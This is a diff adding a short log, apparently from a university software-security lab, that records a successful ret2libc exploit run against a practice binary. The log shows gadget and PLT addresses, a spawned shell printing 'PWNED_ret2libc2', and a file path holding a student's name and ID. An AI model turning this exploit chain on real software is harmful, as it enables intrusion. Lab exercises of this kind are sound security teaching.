@@ -1,0 +1,6 @@
+[*] gets@plt=0x8048460 system@plt=0x8048490 pop_ebx=0x804843d buf2=0x804a080
+[x] Starting local process '/mnt/d/documents/postgraduate/1-1/SoftwareSecurity/homework/lab2/山雨冬_202628014629002_EX2A/山雨冬_202628014629002_ex2A_src/challenges/ret2libc2/bin/ret2libc2'
+[+] Starting local process '/mnt/d/documents/postgraduate/1-1/SoftwareSecurity/homework/lab2/山雨冬_202628014629002_EX2A/山雨冬_202628014629002_ex2A_src/challenges/ret2libc2/bin/ret2libc2': pid 1067
+[*] shell 回显: b'PWNED_ret2libc2'
+[*] Stopped process '/mnt/d/documents/postgraduate/1-1/SoftwareSecurity/homework/lab2/山雨冬_202628014629002_EX2A/山雨冬_202628014629002_ex2A_src/challenges/ret2libc2/bin/ret2libc2' (pid 1067)
+[+] ret2libc2 成功
